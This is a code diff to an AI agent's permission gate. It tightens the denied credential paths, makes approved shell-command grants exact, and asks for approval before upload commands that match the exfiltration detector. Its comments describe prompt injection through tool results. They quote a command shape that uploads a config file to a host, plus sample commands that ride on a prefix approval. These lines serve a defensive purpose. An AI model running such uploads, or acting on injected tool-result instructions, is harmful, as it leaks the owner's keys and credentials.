@@ -184,6 +184,9 @@ _ALWAYS_DENIED_PATHS: tuple[str, ...] = (
     "/*/.ssh",
     "/*/.gnupg",
     "/*/.config/*/*env",
+    # The credentials folder, whole: `*env` named one file, and `env.bak-<date>`, the APNs signing key
+    # (`AuthKey_<id>.p8`) and any token file beside it were readable. The configuration lives in ~/.prometheus.
+    "/*/.config/prometheus",
     "/*/Library/Application Support/Prometheus/pairing",
     "/*/.local/share/prometheus/pairing",
     "/*/.prometheus/data/devices.db*",
@@ -333,6 +336,13 @@ _TRUSTED_COMMAND_PATTERNS: list[str] = []
 _TRUSTED_CMD_FORBIDDEN = re.compile(r"[;&|`\n]|\$\(")
 
 
+def is_single_invocation(command: str) -> bool:
+    """False for a command a remembered grant could never match: one that chains (; & |), substitutes ($( or a
+    backtick) or spans lines. ``Grant.matches`` refuses these, so ``derive_grant`` must not offer to remember one."""
+    return not _TRUSTED_CMD_FORBIDDEN.search(command)
+
+
+
 # ---------------------------------------------------------------------------
 # Origin classification
 # ---------------------------------------------------------------------------
@@ -436,10 +446,12 @@ class Grant:
 
     kind:
       "path_prefix"    — file_path resolves under ``value`` (file tools only).
-      "command_prefix" — bash command starts with ``value`` AND is a single
-                         simple invocation (no ; | & ` $() — same guard as the
-                         trusted allowlist, so a prefix grant can't smuggle a
-                         chained command through).
+      "command_prefix" — the bash command IS ``value`` (surrounding whitespace
+                         aside) AND is a single simple invocation (no ; | & `
+                         $() — same guard as the trusted allowlist). The name
+                         is historical: it matched by prefix until 0.9.21, and
+                         stored rows carry it, so it stays. Exact, because
+                         ``value`` is the whole command the owner approved.
       "tool"           — the tool itself, any target (produced by strict-mode
                          approvals whose reason carries no target).
       "computer_action"— a desktop action matching ``app:verb:delivery``
@@ -558,9 +570,20 @@ class Grant:
         if self.kind == "command_prefix":
             if tool_name != "bash" or not command:
                 return False
-            if _TRUSTED_CMD_FORBIDDEN.search(command):
+            if not is_single_invocation(command):
                 return False  # single-invocation guard, same as trusted list
-            return command.startswith(self.value)
+            # EXACT, not a prefix. `value` is the whole command the owner was shown and approved
+            # (derive_grant: "grant that exact command"), and `startswith` let anything longer ride on that
+            # approval: `echo hi` also allowed `echo hi > ~/.zshrc` and `echo history`, and an empty value
+            # allowed every command, because the guard above does not reject redirections, extra arguments or
+            # a longer word. The kind's name stays `command_prefix` because stored rows say so; an operator who
+            # wants a pattern writes an anchored regex in `security.allowed_commands`.
+            #
+            # BYTE FOR BYTE, with no trimming. `str.strip()` also removes \r, \x0b, \x0c, \x1c-\x1f, \x85,
+            # \xa0 and the Unicode spaces, none of which the shell treats as a blank: `bash deploy.sh\x0c`
+            # ran a different file than the one approved. A trailing space or tab costs one prompt, which is
+            # the safe side of the same rule.
+            return bool(self.value.strip()) and command == self.value
         return False
 
     def to_config_dict(self) -> dict:
@@ -685,7 +708,7 @@ class Grant:
                     f"{self.tool_name} on {self.value} and anything under it"
                 )
         elif self.kind == "command_prefix":
-            what = f"any bash command starting with {self.value!r}"
+            what = f"the bash command {self.value!r}, exactly"
         elif self.kind == COMPUTER_ACTION_KIND:
             # Rendered from the STORED value, not from a live ComputerExtent:
             # a grant read back from config has only its five terms, and the
@@ -1203,8 +1226,9 @@ class SecurityGate:
 
         ``origin``:
           ``"user"``    — request comes from a present human (Telegram, CLI,
-                          Web). Bash commands skip ExfiltrationDetector and
-                          network/install approve-patterns. Always-blocked
+                          Web). Bash commands skip the network/install
+                          approve-patterns; an ExfiltrationDetector match asks
+                          (refused in AUTONOMOUS) instead of being refused. Always-blocked
                           patterns and denied_commands STILL refuse; the
                           write_file workspace gate still applies, as an
                           approval prompt rather than a refusal.
@@ -1234,16 +1258,66 @@ class SecurityGate:
         # extent it assembled, or the reason it could not), never by its name.
         is_computer = computer_action is not None or bool(computer_unknown)
 
-        # Sprint 11: exfiltration check (system origin only — when the user
-        # is not in the loop, network+sensitive-file combos are still blocked.
-        # User-initiated bash bypasses exfil per the trust model: a present
-        # human is responsible for what they ask the agent to send.)
-        if not is_user and self._exfil and tool_name == "bash" and command:
+        # Exfiltration check: a network command that names a sensitive file (a key, a credentials file,
+        # Prometheus's own config). At system origin it is refused, as since Sprint 11. At user origin it used
+        # to be skipped ("a present human is responsible for what they ask the agent to send"), but an owner
+        # turn is not only the owner's words: after a tool result the model may be choosing the command for
+        # whoever wrote that result, and `curl --data-binary @<config> <host>` then ran with no prompt. So an
+        # owner turn now ASKS, every time, before a remembered grant can cover it, and refuses in AUTONOMOUS
+        # (the mode asks nothing, and this is not an approval tier it may waive). Approval rather than refusal
+        # in an owner turn because the detector's patterns also match legitimate owner work (an mTLS client
+        # key, copying a deploy key the owner asked to copy).
+        if self._exfil and tool_name == "bash" and command:
             exfil_match = self._exfil.check_command(command)
-            if exfil_match:
+            if exfil_match and (not is_user or self._mode == PermissionMode.AUTONOMOUS):
                 reason = f"Exfiltration blocked: {exfil_match.reason}"
                 self._audit_log(tool_name, AuditDecision.DENY, reason, command)
                 return PermissionDecision.deny(reason)
+            if exfil_match:
+                # The floor first: an always-blocked pattern or a denied_commands entry in the same line is refused,
+                # as it would be without the upload (appending an upload must never make a refused command askable).
+                floor = self._check_blocked_command(command)
+                if floor:
+                    self._audit_log(tool_name, AuditDecision.DENY, floor, command)
+                    return PermissionDecision.deny(floor)
+                from prometheus.permissions.audit import AuditLogger
+                from prometheus.permissions.exfiltration import (
+                    SENSITIVE_UPLOAD_PREFIX,
+                    came_from_content,
+                    destination_hosts,
+                    reroutes,
+                    unread_destination,
+                )
+
+                hosts = destination_hosts(command)
+                if not hosts:
+                    where = "not recognised from the command line"
+                elif len(hosts) == 1:
+                    where = hosts[0]
+                else:
+                    where = "several: " + ", ".join(hosts) + " (the command names more than one; read it)"
+                if unread_destination(command):
+                    where += ("; the command also gives curl or wget a destination that cannot be read as a host "
+                              "here, so read the command")
+                if reroutes(command):
+                    where += "; the command reroutes the connection (--resolve, --connect-to or a proxy), so the "
+                    where += "real address may differ"
+                # repr, as every other reason in the gate: a newline, an escape or a direction mark in the command
+                # cannot make a line of its own in the prompt. Secrets in the line are masked as in the argument view.
+                shown = AuditLogger.redact_for_consent(command)
+                reason = (f"{SENSITIVE_UPLOAD_PREFIX} ({exfil_match.reason}).\n"
+                          f"Command: {shown!r}\n"
+                          f"Destination: {where}")
+                if came_from_content(command, hosts):
+                    reason += ("\nWARNING: this request matches content the agent read (a tool result or a message "
+                               "that is not yours), not something you asked for. Approve only if you meant to send "
+                               "this file there.")
+                self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, command)
+                # No command in the target: derive_grant then has no extent and mints nothing, so the prompt offers
+                # no lasting scope. A grant could never cover this check (it runs before grants), and offering
+                # /remember for it would be consent under a false description.
+                self._remember_approve_target(reason, file_path=None, command=None)
+                return PermissionDecision.approve(reason)
 
         # AUTONOMOUS mode: suppress the APPROVAL tiers — never the FLOOR.
         #
@@ -1486,11 +1560,12 @@ class SecurityGate:
             )
             return PermissionDecision.allow(level=TrustLevel.AUTO)
 
-        # --- LEVEL 1: cautious — EVERY shell command the model runs → APPROVE
-        # (system origin only, like the network rule below: what the person types is theirs). New app installs
-        # start here: on macOS the daemon has no shell floor, so the prompt is the protection. A remembered
-        # grant (checked earlier) and the operator's trusted-command allowlist (just above) still apply.
-        if tool_name == "bash" and not is_user and self._mode == PermissionMode.CAUTIOUS:
+        # --- LEVEL 1: cautious — EVERY shell command the model runs → APPROVE, in BOTH origins. In a turn the
+        # owner started, the owner asked for the turn; the model wrote the command. This used to skip user origin,
+        # so a write the gate held for approval could go through the shell unasked instead. New app installs start
+        # here: on macOS the daemon has no shell floor, so the prompt is the protection. A remembered grant (checked
+        # earlier) and the operator's trusted-command allowlist (just above) still apply.
+        if tool_name == "bash" and self._mode == PermissionMode.CAUTIOUS:
             reason = f"Shell commands require confirmation in cautious mode: {command!r}"
             self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, command)
             self._remember_approve_target(reason, file_path=None, command=command)
